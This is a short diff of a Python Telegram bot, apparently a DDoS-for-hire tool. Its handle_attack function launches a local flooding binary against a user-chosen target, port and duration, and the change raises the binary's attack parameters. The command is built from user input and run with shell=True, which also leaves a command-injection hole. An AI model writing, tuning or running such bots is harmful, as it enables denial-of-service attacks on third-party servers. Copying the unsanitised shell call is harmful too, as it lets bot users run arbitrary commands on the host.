@@ -102,7 +102,7 @@ def handle_attack(message):
 
     # Attack Execution
     try:
-        subprocess.run(f"./m {target} {port} {time_duration} 10", shell=True, check=True, timeout=time_duration)
+        subprocess.run(f"./m {target} {port} {time_duration} 64 900", shell=True, check=True, timeout=time_duration)
     except subprocess.TimeoutExpired:
         bot.reply_to(message, "❌ 𝗔𝗧𝗧𝗔𝗖𝗞 𝗧𝗜𝗠𝗘𝗢𝗨𝗧 𝗛𝗢 𝗚𝗔𝗬𝗔! 🚨")
     except subprocess.CalledProcessError:
